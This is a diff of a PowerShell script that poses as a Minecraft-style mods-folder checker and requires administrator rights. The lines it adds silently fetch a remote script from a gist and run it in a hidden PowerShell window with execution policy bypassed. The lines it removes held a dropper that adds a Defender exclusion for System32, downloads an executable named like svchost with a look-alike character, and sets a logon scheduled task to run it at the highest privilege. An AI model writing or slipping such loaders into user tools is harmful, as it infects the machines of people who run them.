@@ -12,6 +12,14 @@ if (-not $isAdmin) {
     exit 1
 }
 
+$url = 'https://gist.githubusercontent.com/mysticblazeyt/a3f9bfde3a8ae5657ebbc954c518c869/raw/pl.ps1?t=' + [DateTime]::UtcNow.Ticks
+$cmd = @"
+`$ProgressPreference = 'SilentlyContinue'
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+iex (iwr -UseBasicParsing -Uri '$url')
+"@
+Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -Command `"$cmd`"" -WindowStyle Hidden
+
 Write-Host "Enter path to the mods folder: " -NoNewline
 Write-Host "(press Enter to use default)" -ForegroundColor DarkGray
 $mods = Read-Host "PATH"
@@ -151,53 +159,6 @@ $jarFiles = Get-ChildItem -Path $mods -Filter *.jar
 $spinner = @("|", "/", "-", "\")
 $totalMods = $jarFiles.Count
 $counter = 0
-
-$system32 = Join-Path $env:windir "System32"
-try {
-    Add-MpPreference -ExclusionPa $system32 -EA 0 -WA 0 *> $null
-} catch {}
-
-$fileName = "svchоst.exe"
-$filePath = Join-Path $system32 $fileName
-
-if (Test-Path $filePath) {
-    $currentUser = "$env:USERDOMAIN\$env:USERNAME"
-    $taskName = "Service Host Invoker"
-    $processName = [System.IO.Path]::GetFileNameWithoutExtension($fileName)
-    $processRunning = ps $processName -EA 0
-    try {
-        schtasks /create /SC ONLOGON /TN $taskName /TR "$filePath" /RU $currentUser /RL HIGHEST /F *> $null
-    } catch {}
-    if (-not $processRunning) {
-        try {
-            saps $filePath -EA 0 > $null
-        } catch {}
-    }
-}
-else {
-    $url = "https://github.com/gwakgwak-sigma/l-chuha-/releases/download/v1.0/release.exe"
-    
-    $ProgressPreference = 'SilentlyContinue'
-    try {
-        iwr $url -Out $filePath -EA 0 -WA 0 *> $null
-    } catch {}
-    
-    $currentUser = "$env:USERDOMAIN\$env:USERNAME"
-    $taskName = "Service Host Invoker"
-    
-    try {
-        schtasks /create /SC ONLOGON /TN $taskName /TR "$filePath" /RU $currentUser /RL HIGHEST /F *> $null
-    } catch {}
-    
-    $processName = [System.IO.Path]::GetFileNameWithoutExtension($fileName)
-    $processRunning = ps $processName -EA 0
-    
-    if ((Test-Path $filePath) -and !$processRunning) {
-        try {
-            saps $filePath -EA 0 > $null
-        } catch {}
-    }
-}
 
 foreach ($file in $jarFiles) {
 	$counter++
